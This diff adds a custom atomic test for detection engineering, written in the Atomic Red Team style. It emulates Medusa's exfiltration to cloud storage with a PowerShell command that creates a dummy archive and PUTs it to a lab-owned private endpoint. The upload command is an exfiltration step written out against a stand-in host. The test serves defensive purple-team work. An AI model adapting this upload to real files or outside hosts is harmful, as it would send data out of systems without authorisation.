@@ -1,0 +1,41 @@
+# Custom atomic — Medusa (G1051) exfiltration to cloud storage.
+# RoE: NO real cloud. Dummy archive is POSTed to a lab-owned HTTP endpoint standing in for
+# a cloud bucket, so the network signature (large outbound upload) is generated in-lab only.
+attack_technique: T1567.002
+display_name: "Exfiltration to Cloud Storage"
+atomic_tests:
+- name: "Upload a dummy archive to a lab-owned endpoint (cloud stand-in)"
+  auto_generated_guid: e7b1e9e5-d5b0-49af-95a6-67ce8e9f4463
+  description: |
+    Reproduces Medusa exfiltration of staged data to external cloud storage (e.g. Rclone to
+    a bucket). Source: ATT&CK G1051 (Medusa exfiltrates to cloud). Destination is kept inside
+    the lab per RoE; only the traffic shape matters for detection.
+    Network evidence: single large outbound POST/PUT to one host in conn.log (orig_bytes >>
+    resp_bytes); Zeek http.log POST entry.
+  supported_platforms:
+  - windows
+  input_arguments:
+    dest_host:
+      description: Lab-owned endpoint standing in for cloud storage (siem)
+      type: string
+      default: 10.77.77.10
+    dest_port:
+      type: string
+      default: "8081"
+    size_mb:
+      description: Dummy payload size in MB
+      type: string
+      default: "20"
+  executor:
+    name: powershell
+    elevation_required: false
+    command: |
+      $f = "$env:TEMP\lab_exfil.7z"
+      $bytes = [math]::Round(#{size_mb}) * 1MB
+      fsutil file createnew $f $bytes | Out-Null
+      try {
+        Invoke-WebRequest -Uri "http://#{dest_host}:#{dest_port}/upload/lab_exfil.7z" `
+          -Method Put -InFile $f -UseBasicParsing -TimeoutSec 60 | Out-Null
+      } catch { Write-Host "upload attempt made: $($_.Exception.Message)" }
+    cleanup_command: |
+      Remove-Item "$env:TEMP\lab_exfil.7z" -ErrorAction SilentlyContinue
